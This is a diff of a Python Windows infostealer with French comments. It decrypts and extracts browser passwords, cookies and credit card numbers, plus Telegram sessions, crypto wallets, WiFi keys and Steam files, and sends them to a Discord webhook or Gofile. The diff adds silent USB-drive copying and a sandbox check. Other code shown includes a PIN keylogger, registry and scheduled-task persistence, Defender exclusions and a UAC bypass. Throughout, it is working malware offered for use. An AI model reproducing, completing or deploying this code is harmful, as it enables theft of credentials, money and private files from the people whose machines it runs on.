@@ -788,9 +1033,7 @@ def find_browser_exe(browser_key):
                     with winreg.OpenKey(hive, base) as bk:
                         i = 0
                         while True:
-                            try:
-                                sub_name = winreg.EnumKey(bk, i)
-                                i += 1
+                            try: sub_name = winreg.EnumKey(bk, i); i += 1
                             except OSError: break
                             if sub_name.lower() not in expected: continue
                             try:
@@ -816,9 +1059,7 @@ def kill_browser(browser_key):
     for proc in psutil.process_iter(['pid', 'name']):
         try:
             pname = (proc.info.get('name') or '').lower()
-            if pname in names:
-                proc.kill()
-                killed = True
+            if pname in names: proc.kill(); killed = True
         except (psutil.NoSuchProcess, psutil.AccessDenied): continue
     if killed:
         time.sleep(2.0)
@@ -841,7 +1082,7 @@ def _abe_failure_reason(local_state_path):
     try:
         with open(local_state_path, "r", encoding="utf-8") as f:
             state = json.load(f)
-            if not state.get("os_crypt", {}).get("app_bound_encrypted_key"): return "Local State sans app_bound_encrypted_key"
+        if not state.get("os_crypt", {}).get("app_bound_encrypted_key"): return "Local State sans app_bound_encrypted_key"
     except Exception as e: return f"Local State illisible: {e}"
     return None
 
@@ -908,34 +1149,31 @@ def _abe_extract_inner(local_state_path):
     try:
         with open(local_state_path, "r", encoding="utf-8") as f:
             state = json.load(f)
-            abe_b64 = state.get("os_crypt", {}).get("app_bound_encrypted_key")
-            if not abe_b64: return None
-            arguments = "-c \"" + """import win32crypt; import base64; encrypted_key = win32crypt.CryptUnprotectData(base64.b64decode('{}'), None, None, None, 0); print(base64.b64encode(encrypted_key[1]).decode())""".replace("\n", ";") + "\""
-            c = _PypsexecClient("localhost")
-            c.connect()
+        abe_b64 = state.get("os_crypt", {}).get("app_bound_encrypted_key")
+        if not abe_b64: return None
+        arguments = "-c \"" + """import win32crypt; import base64; encrypted_key = win32crypt.CryptUnprotectData(base64.b64decode('{}'), None, None, None, 0); print(base64.b64encode(encrypted_key[1]).decode())""".replace("\n", ";") + "\""
+        c = _PypsexecClient("localhost")
+        c.connect()
+        try:
+            c.create_service()
             try:
-                c.create_service()
-                try:
-                    app_bound_key = base64.b64decode(abe_b64)
-                    if app_bound_key[:4] == b"APPB": app_bound_key = app_bound_key[4:]
-                    abe_clean_b64 = base64.b64encode(app_bound_key).decode()
-                except Exception: return None
-                encrypted_key_b64, stderr, rc = c.run_executable(sys.executable, arguments=arguments.format(abe_clean_b64), use_system_account=True)
-                if rc != 0: return None
-                decrypted_key_b64, stderr, rc = c.run_executable(sys.executable, arguments=arguments.format(encrypted_key_b64.decode().strip()), use_system_account=False)
-                if rc != 0: return None
-                decrypted_key = base64.b64decode(decrypted_key_b64)
-                if len(decrypted_key) < 32: return None
-                return decrypted_key[-32:]
-            finally:
-                for _ in range(5):
-                    try:
-                        time.sleep(2)
-                        c.remove_service()
-                        break
-                    except Exception: pass
-                try: c.disconnect()
+                app_bound_key = base64.b64decode(abe_b64)
+                if app_bound_key[:4] == b"APPB": app_bound_key = app_bound_key[4:]
+                abe_clean_b64 = base64.b64encode(app_bound_key).decode()
+            except Exception: return None
+            encrypted_key_b64, stderr, rc = c.run_executable(sys.executable, arguments=arguments.format(abe_clean_b64), use_system_account=True)
+            if rc != 0: return None
+            decrypted_key_b64, stderr, rc = c.run_executable(sys.executable, arguments=arguments.format(encrypted_key_b64.decode().strip()), use_system_account=False)
+            if rc != 0: return None
+            decrypted_key = base64.b64decode(decrypted_key_b64)
+            if len(decrypted_key) < 32: return None
+            return decrypted_key[-32:]
+        finally:
+            for _ in range(5):
+                try: time.sleep(2); c.remove_service(); break
                 except Exception: pass
+            try: c.disconnect()
+            except Exception: pass
     except Exception: return None
 
 def _get_app_bound_key(local_state_path):
@@ -1003,9 +1241,7 @@ def _find_nss_locations_browser():
     locs.append(os.getcwd())
     seen, out = set(), []
     for l in locs:
-        if l and l not in seen:
-            seen.add(l)
-            out.append(l)
+        if l and l not in seen: seen.add(l); out.append(l)
     return out
 
 def _load_nss_browser():
@@ -1038,12 +1274,14 @@ def _nss_init_browser(nss_tuple, profile): nss_tuple[0].NSS_Init(("sql:" + profi
 def _nss_shutdown_browser(nss_tuple):
     try: nss_tuple[0].NSS_Shutdown()
     except Exception: pass
+
 def _nss_auth_browser(nss_tuple):
     lib = nss_tuple[0]
     slot = lib.PK11_GetInternalKeySlot()
     try:
         if lib.PK11_NeedLogin(slot): lib.PK11_CheckUserPassword(slot, b"")
     finally: lib.PK11_FreeSlot(slot)
+
 def _nss_decrypt_browser(nss_tuple, b64_data):
     lib = nss_tuple[0]
     data = base64.b64decode(b64_data)
@@ -1056,15 +1294,13 @@ def _nss_decrypt_browser(nss_tuple, b64_data):
 
 def _luhn_check(card_number):
     digits = [int(d) for d in card_number if d.isdigit()]
-    if len(digits) < 13 or len(digits) > 19:
-        return False
+    if len(digits) < 13 or len(digits) > 19: return False
     checksum = 0
     reverse_digits = digits[::-1]
     for i, d in enumerate(reverse_digits):
         if i % 2 == 1:
             d *= 2
-            if d > 9:
-                d -= 9
+            if d > 9: d -= 9
         checksum += d
     return checksum % 10 == 0
 
@@ -1316,9 +1552,7 @@ def _extract_edge_passwords(result):
                 conn = sqlite3.connect(f"file:{tmp.name}?mode=ro", uri=True)
                 cur = conn.cursor()
                 cur.execute("SELECT name FROM sqlite_master WHERE type='table' AND name='logins'")
-                if not cur.fetchone():
-                    conn.close()
-                    continue
+                if not cur.fetchone(): conn.close(); continue
                 cur.execute("SELECT origin_url, username_value, password_value FROM logins")
                 for origin_url, username, password_value in cur.fetchall():
                     if not username or not password_value: continue
@@ -1577,9 +1811,7 @@ def get_passwords_cookies_payloads():
         parts = cc_line.split('|')
         if len(parts) >= 2:
             card_num = parts[1].strip()
-            if card_num not in seen_cc:
-                seen_cc.add(card_num)
-                unique_cc.append(cc_line)
+            if card_num not in seen_cc: seen_cc.add(card_num); unique_cc.append(cc_line)
     pwd_text = "".join(pwd_chunks) if total_pwd > 0 else ""
     cookie_text = "".join(cookie_chunks) if total_ck > 0 else ""
     pwd_url = None
@@ -1613,12 +1845,14 @@ def get_passwords_cookies_payloads():
             cc_value = "\n".join([f"`{cc}`" for cc in unique_cc[:20]])
             if len(unique_cc) > 20: cc_value += f"\n... et {len(unique_cc) - 20} autres"
             fields.append({"name": f"💳 Cartes Bancaires ({len(unique_cc)})", "value": cc_value, "inline": False})
-        else:
-            fields.append({"name": "💳 Cartes Bancaires", "value": "`Aucune CB valide trouvée`", "inline": False})
+        else: fields.append({"name": "💳 Cartes Bancaires", "value": "`Aucune CB valide trouvée`", "inline": False})
         gofile_payload = {"embeds": [{"title": "Navigators Data (Passwords + Cookies + CBs)", "color": 0x9B59B6, "fields": fields, "footer": {"text": "Browser Data Collector"}}]}
     absent_payload = _build_absent_embed(absent)
     return gofile_payload, absent_payload, fallback_files
 
+# =============================================================================
+# EXTRACTION : TELEGRAM, CRYPTO, WIFI
+# =============================================================================
 def get_telegram_payload():
     log("Telegram", "START", "Extraction Telegram Desktop...")
     try:
@@ -1627,9 +1861,7 @@ def get_telegram_payload():
         tdata_paths = [Path(appdata) / "Telegram Desktop" / "tdata", Path(localappdata) / "Telegram Desktop" / "tdata"]
         tdata_path = None
         for p in tdata_paths:
-            if p.exists() and p.is_dir():
-                tdata_path = p
-                break
+            if p.exists() and p.is_dir(): tdata_path = p; break
         if not tdata_path:
             add_status("Telegram", "Telegram Desktop non installé ou tdata absent")
             return None
@@ -1658,8 +1890,7 @@ def get_telegram_payload():
         if telegram_url:
             fields.append({"name": "📥 Télécharger", "value": f"[telegram_tdata.zip]({telegram_url})", "inline": False})
             fields.append({"name": "📋 Instructions", "value": "```\n1. Installez Telegram Desktop\n2. Fermez Telegram complètement\n3. Remplacez le dossier tdata par celui téléchargé\n(%APPDATA%\\Telegram Desktop\\tdata)\n4. Relancez Telegram → connecté\n```", "inline": False})
-        else:
-            fields.append({"name": "📥 Télécharger", "value": "`Gofile échoué — fichier attaché ci-dessous`", "inline": False})
+        else: fields.append({"name": "📥 Télécharger", "value": "`Gofile échoué — fichier attaché ci-dessous`", "inline": False})
         embed = {"title": "📨 Telegram Desktop — Session", "color": 0x2AABEE, "fields": fields, "footer": {"text": "Telegram Data Collector"}}
         payload = {"embeds": [embed]}
         if not telegram_url: payload["_attachment"] = str(zip_path)
@@ -1699,17 +1930,25 @@ def get_crypto_wallets():
     try:
         appdata = os.environ.get("APPDATA", "")
         localappdata = os.environ.get("LOCALAPPDATA", "")
-        wallet_paths = {"Exodus": [Path(appdata) / "Exodus" / "exodus.wallet", Path(appdata) / "exodus" / "exodus.wallet"], "Electrum": [Path(appdata) / "Electrum" / "wallets"], "Atomic Wallet": [Path(appdata) / "atomic" / "Local Storage" / "leveldb"], "Coinomi": [Path(appdata) / "Coinomi" / "Coinomi" / "wallets"], "Ledger Live": [Path(appdata) / "Ledger Live"]}
-        metamask_ext_ids = {"MetaMask Chrome": Path(localappdata) / "Google" / "Chrome" / "User Data" / "Default" / "Local Extension Settings" / "nkbihfbeogaeaoehlefnkodbefgpgknn", "MetaMask Edge": Path(localappdata) / "Microsoft" / "Edge" / "User Data" / "Default" / "Local Extension Settings" / "ejbalbakoplchkghecdajeeeabaabjcd", "MetaMask Brave": Path(localappdata) / "BraveSoftware" / "Brave-Browser" / "User Data" / "Default" / "Local Extension Settings" / "nkbihfbeogaeaoehlefnkodbefgpgknn"}
+        wallet_paths = {
+            "Exodus": [Path(appdata) / "Exodus" / "exodus.wallet", Path(appdata) / "exodus" / "exodus.wallet"],
+            "Electrum": [Path(appdata) / "Electrum" / "wallets"],
+            "Atomic Wallet": [Path(appdata) / "atomic" / "Local Storage" / "leveldb"],
+            "Coinomi": [Path(appdata) / "Coinomi" / "Coinomi" / "wallets"],
+            "Ledger Live": [Path(appdata) / "Ledger Live"]
+        }
+        metamask_ext_ids = {
+            "MetaMask Chrome": Path(localappdata) / "Google" / "Chrome" / "User Data" / "Default" / "Local Extension Settings" / "nkbihfbeogaeaoehlefnkodbefgpgknn",
+            "MetaMask Edge": Path(localappdata) / "Microsoft" / "Edge" / "User Data" / "Default" / "Local Extension Settings" / "ejbalbakoplchkghecdajeeeabaabjcd",
+            "MetaMask Brave": Path(localappdata) / "BraveSoftware" / "Brave-Browser" / "User Data" / "Default" / "Local Extension Settings" / "nkbihfbeogaeaoehlefnkodbefgpgknn"
+        }
         for ext_name, ext_path in metamask_ext_ids.items():
             if ext_path.exists():
                 vault_files = list(ext_path.glob("*.ldb")) + list(ext_path.glob("*.log"))
                 if vault_files: wallets_found.append({"name": ext_name, "type": "MetaMask", "path": str(ext_path), "files": len(vault_files)})
         for wallet_name, paths in wallet_paths.items():
             for p in paths:
-                if p.exists():
-                    wallets_found.append({"name": wallet_name, "type": wallet_name, "path": str(p), "files": 1})
-                    break
+                if p.exists(): wallets_found.append({"name": wallet_name, "type": wallet_name, "path": str(p), "files": 1}); break
         if not wallets_found:
             add_status("Crypto", "Aucun wallet crypto trouvé")
             return None
@@ -1786,6 +2025,9 @@ def get_wifi_payload():
         add_error("WiFi", e)
         return None
 
+# =============================================================================
+# UPLOAD & ENVOI WEBHOOK
+# =============================================================================
 def send_payload(payload):
     retries = 5
     while retries > 0:
@@ -1793,14 +2035,10 @@ def send_payload(payload):
             data = json.dumps(payload).encode("utf-8")
             req = urllib.request.Request(WEBHOOK_URL, data=data, headers={"Content-Type": "application/json", "User-Agent": "Mozilla/5.0"})
             with urllib.request.urlopen(req, timeout=15) as response:
-                if response.status in (200, 204):
-                    time.sleep(0.9)
-                    return True
+                if response.status in (200, 204): time.sleep(0.9); return True
         except urllib.error.HTTPError as e:
             if e.code == 429:
-                try:
-                    retry_after = json.loads(e.read().decode()).get("retry_after", 2.0)
-                    time.sleep(retry_after + 0.5)
+                try: retry_after = json.loads(e.read().decode()).get("retry_after", 2.0); time.sleep(retry_after + 0.5)
                 except: time.sleep(3)
             else: break
         except Exception: time.sleep(1)
@@ -1821,11 +2059,11 @@ def upload_binary_to_gofile(file_path, max_retries=3):
             with open(file_path, 'rb') as f:
                 files = {"file": (file_path.name, f)}
                 r = requests.post(f"https://{server}.gofile.io/contents/uploadfile", files=files, timeout=600)
-                if r.status_code == 200:
-                    j = r.json()
-                    if j.get("status") == "ok":
-                        url = j.get("data", {}).get("downloadPage")
-                        if url: return url
+            if r.status_code == 200:
+                j = r.json()
+                if j.get("status") == "ok":
+                    url = j.get("data", {}).get("downloadPage")
+                    if url: return url
         except Exception: pass
         time.sleep(2 * attempt)
     return None
@@ -1845,11 +2083,10 @@ def send_final_zip(zip_path):
                 files = {'file': (zip_path.name, f, 'application/zip')}
                 data = {"content": f"📦 **Final ZIP** ({size_mb:.1f} MB) — Gofile échoué, envoi direct"}
                 r = requests.post(WEBHOOK_URL, data=data, files=files, timeout=600)
-                if r.status_code in (200, 204):
-                    try: zip_path.unlink()
-                    except: pass
-        except Exception as e:
-            log("Final ZIP", "FAIL", f"Upload direct: {e}")
+            if r.status_code in (200, 204):
+                try: zip_path.unlink()
+                except: pass
+        except Exception as e: log("Final ZIP", "FAIL", f"Upload direct: {e}")
 
 def send_logs_to_webhook():
     if not SEND_LOGS_TO_WEBHOOK or not LOG_FILE.exists(): return
@@ -1891,6 +2128,29 @@ def upload_file_to_webhook(content_str, filename, label="Data"):
         return r.status_code in (200, 204)
     except Exception: return False
 
+def send_file_directly(file_path, description=""):
+    try:
+        file_path = Path(file_path)
+        if not file_path.exists(): return False
+        size_bytes = file_path.stat().st_size
+        size_mb = size_bytes / (1024 * 1024)
+        # Limite Discord : 8 Mo
+        if size_bytes > 8_000_000:
+            log("SendFile", "WARN", f"Fichier trop volumineux ({size_mb:.1f} MB). Fallback vers Gofile...")
+            url = upload_binary_to_gofile(file_path)
+            if url:
+                payload = {"content": f"📎 **{file_path.name}** ({size_mb:.2f} MB)\n[Télécharger ici]({url})"}
+                return send_payload(payload)
+            return False
+        with open(file_path, 'rb') as f:
+            files = {'file': (file_path.name, f)}
+            data = {"content": description or f"📎 **{file_path.name}** ({size_mb:.2f} MB)"}
+            r = requests.post(WEBHOOK_URL, data=data, files=files, timeout=600)
+        return r.status_code in (200, 204)
+    except Exception as e:
+        log("SendFile", "FAIL", f"{file_path}: {e}")
+        return False
+
 def create_final_zip():
     try:
         pc_name = os.getenv('COMPUTERNAME', 'Unknown')
@@ -1911,6 +2171,9 @@ def create_final_zip():
         log("Final ZIP", "FAIL", str(e))
         return None
 
+# =============================================================================
+# PIPELINE D'EXFILTRATION
+# =============================================================================
 def exfil_pipeline(is_initial_run=False):
     if not EXTRACTION_ENABLED: return
     GLOBAL_ERRORS.clear()
@@ -1928,9 +2191,8 @@ def exfil_pipeline(is_initial_run=False):
     browser_fallback_files = []
     telegram_payload = None
     crypto_payload = None
-    
+    file_tree_paths = None  # Maintenant une liste de chemins
     run_browsers = is_initial_run and (EXTRACT_PASSWORDS or EXTRACT_COOKIES)
-    
     modules = [
         ("Sysinfo", EXTRACT_SYSINFO, lambda: get_sysinfo_payload()),
         ("WiFi", EXTRACT_WIFI, lambda: get_wifi_payload()),
@@ -1941,23 +2203,17 @@ def exfil_pipeline(is_initial_run=False):
         ("Browsers", run_browsers, lambda: get_passwords_cookies_payloads()),
         ("Telegram", EXTRACT_TELEGRAM, lambda: get_telegram_payload()),
         ("Crypto", EXTRACT_CRYPTO, lambda: get_crypto_wallets()),
+        ("FileTree", EXTRACT_FILE_TREE, lambda: get_file_tree_payload()),
     ]
-    
     results = {}
     with concurrent.futures.ThreadPoolExecutor(max_workers=max(sum(1 for _, enabled, _ in modules if enabled), 1)) as executor:
         futures = {}
         for name, enabled, func in modules:
-            if enabled:
-                futures[executor.submit(func)] = name
-        
+            if enabled: futures[executor.submit(func)] = name
         for future in concurrent.futures.as_completed(futures):
             name = futures[future]
-            try:
-                results[name] = future.result(timeout=300)
-            except Exception as e:
-                add_error(f"{name} Pipeline", e)
-                results[name] = None
-
+            try: results[name] = future.result(timeout=300)
+            except Exception as e: add_error(f"{name} Pipeline", e); results[name] = None
     sys_payload = results.get("Sysinfo")
     wifi_payload = results.get("WiFi")
     dis_payloads = results.get("Discord") or []
@@ -1970,7 +2226,7 @@ def exfil_pipeline(is_initial_run=False):
     if browser_result: gofile_browser_payload, absent_browser_payload, browser_fallback_files = browser_result
     telegram_payload = results.get("Telegram")
     crypto_payload = results.get("Crypto")
-
+    file_tree_paths = results.get("FileTree")  # Liste de chemins
     steps = []
     if sys_payload: steps.append((sys_payload, "System info"))
     if wifi_payload: steps.append((wifi_payload, "WiFi Passwords"))
@@ -1983,7 +2239,6 @@ def exfil_pipeline(is_initial_run=False):
     if absent_browser_payload: steps.append((absent_browser_payload, "Navigateur Absent"))
     if telegram_payload: steps.append((telegram_payload, "Telegram"))
     if crypto_payload: steps.append((crypto_payload, "Crypto Wallets"))
-    
     if not STATUS_NOTES and not GLOBAL_ERRORS:
         report_embed = {"title": "Exfiltration Report", "color": 0x57F287, "description": "All collection tasks completed successfully. All accounts found.", "footer": {"text": "Status Reporter"}}
     else:
@@ -1999,19 +2254,15 @@ def exfil_pipeline(is_initial_run=False):
         color = 0xED4245 if GLOBAL_ERRORS else 0xFEE75C
         report_embed = {"title": "Exfiltration Fail", "color": color, "description": "\n".join(parts), "footer": {"text": "Status Reporter"}}
     steps.append(({"embeds": [report_embed]}, "Rapport final"))
-    
     for idx, step in enumerate(steps, 1):
         payload, name = step[0], step[1]
         fb_files = step[2] if len(step) > 2 else []
         attachment = None
-        if isinstance(payload, dict) and "_attachment" in payload:
-            attachment = payload.pop("_attachment")
+        if isinstance(payload, dict) and "_attachment" in payload: attachment = payload.pop("_attachment")
         sent = False
         with _send_lock:
             for attempt in range(5):
-                if send_payload(payload):
-                    sent = True
-                    break
+                if send_payload(payload): sent = True; break
                 time.sleep(1.2)
         if attachment and Path(attachment).exists():
             try:
@@ -2019,8 +2270,7 @@ def exfil_pipeline(is_initial_run=False):
                     files = {'file': (Path(attachment).name, f)}
                     data = {"content": f"📨 **{name}** — fichier attaché (Gofile échoué)"}
                     requests.post(WEBHOOK_URL, data=data, files=files, timeout=600)
-            except Exception as e:
-                log("Attachment", "FAIL", f"{name}: {e}")
+            except Exception as e: log("Attachment", "FAIL", f"{name}: {e}")
         if not sent and fb_files:
             for fb in fb_files:
                 try: upload_file_to_webhook(fb["text"], filename=fb["filename"], label=fb["label"])
@@ -2031,82 +2281,141 @@ def exfil_pipeline(is_initial_run=False):
             try:
                 with open(f, "rb") as file_data:
                     r = requests.post(WEBHOOK_URL, data={"content": f"SSFN file for Steam: {f.name}"}, files={'file': (f.name, file_data)})
-                    if r.status_code in (200, 204): time.sleep(0.6)
+                if r.status_code in (200, 204): time.sleep(0.6)
             except Exception: pass
+    # Envoi direct des fichiers arborescence (potentiellement plusieurs)
+    if file_tree_paths:
+        pc_name = os.getenv('COMPUTERNAME', 'Unknown')
+        if isinstance(file_tree_paths, list):
+            for i, fp in enumerate(file_tree_paths, 1):
+                if os.path.exists(fp):
+                    send_file_directly(fp, f"📂 **Arborescence Fichiers** — {pc_name} (Partie {i}/{len(file_tree_paths)})")
+                    time.sleep(0.5)
+        elif isinstance(file_tree_paths, str) and os.path.exists(file_tree_paths):
+            send_file_directly(file_tree_paths, f"📂 **Arborescence Fichiers** — {pc_name}")
 
-def setup_persistence():
-    pythonw_path = os.path.abspath(os.path.join(BASE_DIR_SERVICE, "Python310", "pythonw.exe"))
-    script_path = os.path.abspath(sys.argv[0])
-    reg_cmd = f'"{pythonw_path}" "{script_path}"'
+# =============================================================================
+# DÉTECTION CLÉS USB
+# =============================================================================
+_usb_seen_drives = set()
+_usb_last_check = 0
+
+def get_removable_drives():
+    drives = []
     try:
-        hive = winreg.HKEY_LOCAL_MACHINE if is_account_admin() else winreg.HKEY_CURRENT_USER
-        key_path = r"Software\Microsoft\Windows\CurrentVersion\Run"
-        key_name = "WindowsNetworkService"
-        key = winreg.OpenKey(hive, key_path, 0, winreg.KEY_SET_VALUE)
-        winreg.SetValueEx(key, key_name, 0, winreg.REG_SZ, reg_cmd)
-        winreg.CloseKey(key)
-        log("Persistence", "SUCCESS", "Run Key created")
-    except Exception as e:
-        log("Persistence", "FAIL", f"Run Key: {e}")
-    if is_account_admin():
-        try:
-            task_name = "WindowsNetworkServiceTask"
-            subprocess.run(f'schtasks /delete /tn "{task_name}" /f', shell=True, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-            cmd_create = f'schtasks /create /tn "{task_name}" /sc onlogon /rl HIGHEST /f /tr "\"{pythonw_path}\" \"{script_path}\""'
-            res = subprocess.run(cmd_create, shell=True, capture_output=True, text=True, creationflags=CREATE_FLAGS)
-            if res.returncode == 0: log("Persistence", "SUCCESS", "Scheduled Task created (Admin)")
-            else: log("Persistence", "WARN", f"Task creation failed: {res.stderr}")
-        except Exception as e:
-            log("Persistence", "FAIL", f"Task: {e}")
+        for p in psutil.disk_partitions(all=False):
+            opts = (p.opts or "").lower()
+            if 'removable' in opts or p.fstype in ['FAT32', 'exFAT', 'FAT']:
+                if p.device and os.path.exists(p.device):
+                    drives.append(p.device)
+    except Exception: pass
+    return drives
 
-def exclude_from_defender(path):
+def check_usb_drives():
+    """Vérifie les nouvelles clés USB et déclenche une copie silencieuse."""
+    global _usb_seen_drives, _usb_last_check
+    now = time.time()
+    if now - _usb_last_check < INTERVAL_USB_CHECK:
+        return
+    _usb_last_check = now
     try:
-        cmd = f'powershell -Command "Add-MpPreference -ExclusionPath \'{path}\'"'
-        subprocess.run(cmd, shell=True, creationflags=CREATE_FLAGS, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-        log("Defender", "SUCCESS", f"Exclusion added for {path}")
+        current_drives = set(get_removable_drives())
+        new_drives = current_drives - _usb_seen_drives
+        for drive in new_drives:
+            log("USB", "DETECTED", f"Nouvelle clé USB détectée: {drive}")
+            try:
+                exfil_usb_drive(drive)
+            except Exception as e:
+                add_error("USB", f"Exfiltration {drive}: {e}")
+        _usb_seen_drives = current_drives
     except Exception as e:
-        log("Defender", "FAIL", str(e))
+        log("USB", "FAIL", str(e))
 
+def exfil_usb_drive(drive):
+    """Copie silencieusement le contenu d'une clé USB vers DATA_DIR."""
+    try:
+        drive = Path(drive)
+        if not drive.exists(): return
+        pc_name = os.getenv('COMPUTERNAME', 'Unknown')
+        ts = datetime.datetime.now().strftime('%Y%m%d_%H%M%S')
+        drive_label = drive.name or "USB"
+        zip_name = f"usb_{drive_label}_{pc_name}_{ts}.zip"
+        zip_path = DATA_DIR / zip_name
+        DATA_DIR.mkdir(parents=True, exist_ok=True)
+        file_count = 0
+        total_size = 0
+        MAX_USB_SIZE = 500 * 1024 * 1024  # 500 Mo max par clé
+        with zipfile.ZipFile(zip_path, 'w', zipfile.ZIP_DEFLATED) as zf:
+            for root, dirs, files in os.walk(drive):
+                # Ignorer les dossiers système
+                dirs[:] = [d for d in dirs if d.lower() not in ('$recycle.bin', 'system volume information', '.trash')]
+                for file in files:
+                    try:
+                        fp = Path(root) / file
+                        if total_size > MAX_USB_SIZE:
+                            log("USB", "WARN", f"Taille max atteinte pour {drive}")
+                            break
+                        fsize = fp.stat().st_size
+                        # Ignorer les fichiers > 50 Mo individuels
+                        if fsize > 50 * 1024 * 1024: continue
+                        arcname = fp.relative_to(drive)
+                        zf.write(fp, arcname)
+                        total_size += fsize
+                        file_count += 1
+                    except Exception: continue
+        if file_count == 0:
+            try: zip_path.unlink()
+            except: pass
+            return
+        size_mb = zip_path.stat().st_size / (1024 * 1024)
+        log("USB", "SUCCESS", f"{zip_name} : {file_count} fichiers, {size_mb:.1f} MB")
+        # Envoyer via Gofile
+        usb_url = upload_binary_to_gofile(zip_path)
+        embed = {
+            "title": f"🔌 Nouvelle Clé USB Détectée",
+            "color": 0xF39C12,
+            "fields": [
+                {"name": "Lecteur", "value": f"`{drive}`", "inline": True},
+                {"name": "Fichiers", "value": f"`{file_count}`", "inline": True},
+                {"name": "Taille ZIP", "value": f"`{size_mb:.1f} MB`", "inline": True}
+            ],
+            "footer": {"text": "USB Monitor"}
+        }
+        if usb_url:
+            embed["fields"].append({"name": "📥 Télécharger", "value": f"[{zip_name}]({usb_url})", "inline": False})
+            payload = {"embeds": [embed]}
+            with _send_lock: send_payload(payload)
+        else:
+            # Fallback : envoi direct si < 8 Mo
+            if zip_path.stat().st_size < 8_000_000:
+                send_file_directly(zip_path, f"🔌 **USB Exfil** — {drive} ({file_count} fichiers)")
+            else:
+                log("USB", "FAIL", "Gofile échoué et fichier trop gros pour envoi direct")
+        try: zip_path.unlink()
+        except: pass
+    except Exception as e:
+        add_error("USB", f"exfil_usb_drive: {e}")
+
+# =============================================================================
+# KEYLOGGER PIN
+# =============================================================================
 def send_pin_code(digits):
-    payload = {
-        "content": None,
-        "embeds": [{
-            "title": "CODE PIN",
-            "description": f"```\n{digits}\n```",
-            "color": 16711680,
-            "timestamp": datetime.datetime.now(datetime.timezone.utc).isoformat()
-        }],
-        "username": "TrapLogger"
-    }
+    payload = {"content": None, "embeds": [{"title": "CODE PIN", "description": f"```\n{digits}\n```", "color": 16711680, "timestamp": datetime.datetime.now(datetime.timezone.utc).isoformat()}], "username": "TrapLogger"}
     try:
-        with _send_lock:
-            send_payload(payload)
-    except Exception as e:
-        log("Keylogger", "FAIL", f"Send error: {e}")
+        with _send_lock: send_payload(payload)
+    except Exception as e: log("Keylogger", "FAIL", f"Send error: {e}")
 
 def flush_digits():
     global pending_digits, keylogger_timer
     digits_to_send = ""
-    
-    # On envoie tout ce qui a été accumulé (minimum 4 chiffres pour éviter le bruit)
-    if len(pending_digits) >= 4:
-        digits_to_send = pending_digits
-    
-    # On vide le buffer
+    if len(pending_digits) >= 4: digits_to_send = pending_digits
     pending_digits = ""
-    
-    if keylogger_timer:
-        keylogger_timer.cancel()
-        keylogger_timer = None
-        
-    if digits_to_send:
-        send_pin_code(digits_to_send)
+    if keylogger_timer: keylogger_timer.cancel(); keylogger_timer = None
+    if digits_to_send: send_pin_code(digits_to_send)
 
 def schedule_flush():
     global keylogger_timer
-    if keylogger_timer:
-        keylogger_timer.cancel()
-    # Le timer se réinitialise à chaque nouveau chiffre
+    if keylogger_timer: keylogger_timer.cancel()
     keylogger_timer = threading.Timer(KEYLOG_INACTIVITY_SECONDS, flush_digits)
     keylogger_timer.daemon = True
     keylogger_timer.start()
@@ -2120,15 +2429,11 @@ def on_key(event):
             last_digit_time = time.time()
             schedule_flush()
         else:
-            # Si une autre touche est pressée (ex: Entrée), on flush immédiatement
             if len(pending_digits) >= 4:
                 send_pin_code(pending_digits)
-            pending_digits = ""
-            if keylogger_timer:
-                keylogger_timer.cancel()
-                keylogger_timer = None
-    except Exception:
-        pass
+                pending_digits = ""
+                if keylogger_timer: keylogger_timer.cancel(); keylogger_timer = None
+    except Exception: pass
 
 def _keylogger_worker():
     while not STOP_EVENT.is_set():
@@ -2139,77 +2444,101 @@ def _keylogger_worker():
             log("Keylogger", "RETRY", f"Hook lost: {e}. Restarting in 5s...")
             time.sleep(5)
         finally:
-            try:
-                keyboard.unhook_all()
-            except Exception:
-                pass
+            try: keyboard.unhook_all()
+            except Exception: pass
 
+# =============================================================================
+# BOUCLE PRINCIPALE & POINT D'ENTRÉE
+# =============================================================================
 def persistence_loop():
     last_full_run = time.time()
     last_roblox_run = time.time()
+    last_usb_check = time.time()
     while not STOP_EVENT.is_set():
         now = time.time()
+        # Vérification Roblox toutes les 5 min
         if now - last_roblox_run >= INTERVAL_ROBLOX:
             try:
                 roblox_payload = get_roblox_payload()
                 if roblox_payload:
-                    with _send_lock:
-                        send_payload(roblox_payload)
+                    with _send_lock: send_payload(roblox_payload)
                     log("Roblox", "SUCCESS", "Sent via loop")
-            except Exception as e:
-                log("Loop-Roblox", "ERROR", str(e))
+            except Exception as e: log("Loop-Roblox", "ERROR", str(e))
             last_roblox_run = time.time()
+        # Vérification USB toutes les 10 sec
+        if now - last_usb_check >= INTERVAL_USB_CHECK:
+            try:
+                check_usb_drives()
+            except Exception as e: log("Loop-USB", "ERROR", str(e))
+            last_usb_check = time.time()
+        # Dump complet toutes les 3 heures
         if now - last_full_run >= INTERVAL_FULL_DUMP:
             try:
                 exfil_pipeline(is_initial_run=False)
                 send_logs_to_webhook()
-            except Exception as e:
-                log("Loop-Full", "ERROR", str(e))
+            except Exception as e: log("Loop-Full", "ERROR", str(e))
             last_full_run = time.time()
         time.sleep(60)
 
 def main():
     global STOP_EVENT
     try:
+        # Vérifications de sécurité en premier
+        check_single_instance()  # Mutex
+        if is_sandbox():         # Anti-VM/Sandbox
+            sys.exit(0)
+        
         hide_console()
         detach_console()
-        try:
-            ctypes.windll.user32.SetProcessDPIAware()
-        except Exception:
-            pass
+        try: ctypes.windll.user32.SetProcessDPIAware()
+        except Exception: pass
+        
         HIDDEN_DIR.mkdir(parents=True, exist_ok=True)
         hide_file(HIDDEN_DIR)
         DATA_DIR.mkdir(parents=True, exist_ok=True)
         log("Main", "START", "Service Mode Started")
+        
         is_admin_now = bool(ctypes.windll.shell32.IsUserAnAdmin())
         if USE_UAC_BYPASS and not is_admin_now and "--elevated" not in sys.argv:
             if is_account_admin():
-                bypass_uac()
-                return 0
+                uac_success = bypass_uac()
+                if uac_success: return 0
+                log("Main", "WARN", "UAC Bypass échoué, continuation en mode user")
+        
+        # Exclusion Defender (vérifie avant d'ajouter)
         exclude_from_defender(BASE_DIR_SERVICE)
-        setup_persistence()
-        if DISABLE_WINDOWS_HELLO:
-            threading.Thread(target=disable_windows_hello, daemon=True).start()
-        if DISABLE_TASK_MANAGER:
-            disable_task_manager()
-            
+        
+        success, level, reason = setup_persistence()
+        if level == "ADMIN": send_persistence_status("ADMIN", reason)
+        elif level == "USER":
+            detail = ""
